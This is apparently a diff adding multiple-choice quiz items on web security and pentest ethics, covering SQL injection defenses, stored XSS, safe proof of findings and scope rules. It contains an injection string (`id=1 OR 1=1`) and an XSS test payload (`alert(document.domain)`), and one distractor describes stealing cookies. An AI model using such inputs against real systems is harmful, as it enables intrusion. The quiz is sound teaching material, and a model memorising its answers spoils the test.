+A UUID is obscurity, not authorization. The root problem is the missing access check.
+
+=== b651aee295593845
+What is the main defense against SQL injection?
+
+=== d0dcfffc67a2bb42
+Parameterized queries (prepared statements)
+
+=== 3aeba957422404bd
+Removing quotes
+
+=== 16d26759f054f8f2
+Only a WAF
+
+=== 16d2a82546e0502e
+Hiding error messages
+
+=== a7a8a12fb81442fa
+Parameters separate data from code; the rest are just extra layers.
+
+=== cb1bcff93dc6d9e5
+Why doesn't removing quotes (or escaping) replace parameterized queries?
+
+=== 26ea8637159547e3
+It does replace them, there is no difference
+
+=== caa261c527ecb26f
+In numeric fields, injection is possible without quotes (`id=1 OR 1=1`), and encoding quirks get around filters; a parameter is never executed as code
+
+=== 0413fab86e52b268
+Quotes aren't used in SQL
+
+=== 1b18e7d934fee7b1
+Parameterized queries are simply faster
+
+=== 9df396065eadb8ac
+A filter guesses at "bad characters"; a parameter separates data and code at the level of structure.
+
+=== b3ae331ac41a2839
+Why is stored XSS more dangerous than reflected?
+
+=== 863a8ff863e2da18
+It affects only admins
+
+=== db565b6e444a380e
+It breaks HTTPS
+
+=== d88e40d69e570e4c
+The script is stored on the server and runs for everyone who opens the page
+
+=== b2e7080f792f07d1
+It is easier to find
+
+=== fc6fbf127d2c9ed2
+For reflected, the victim must follow a special link; for stored, nothing is needed.
+
+=== 7618553f9a684b2a
+You found stored XSS in a comment field. How do you prove it safely?
+
+=== 7a8a66dfe9a4e465
+Place a script that sends other users' cookies to my server
+
+=== 028ec90a2e4564f2
+Change the home page and take a screenshot
+
+=== b0b3365f19283312
+Place nothing, just write down the suspicion
+
+=== ff34057dd96e62ef
+Confirm with a harmless payload like `alert(document.domain)` where only the test account sees it, and then delete it
+
+=== 4be9cc3afa47f04f
+Stored XSS hits real users, so the payload is harmless, the visibility is narrow and the traces are cleaned up.
+
+=== 95d60fd60f97e00b
+During the test you find a server outside the scope. What do you do?
+
+=== 9022b0d3d4c615f9
+Check it quickly and add it to the report
+
+=== 4183b275e7f451ea
+Don't touch it and tell the client
+
+=== 2fc3e8ec7837a4f1
+Only scan the ports
+
+=== 3e8a3b4a0ea9744c
+Ignore it
+
+=== 1ca6cee96369ebcc
+Any action outside the scope counts as unauthorized.
+
+=== 3fb8940896907c49
+On an in-scope server you find a web shell left by another attacker. What do you do?
+
+=== 9eef2c6fc9b0ccc9
+Stop the test and tell the client right away through the emergency contact in the RoE; don't touch the shell, it is evidence
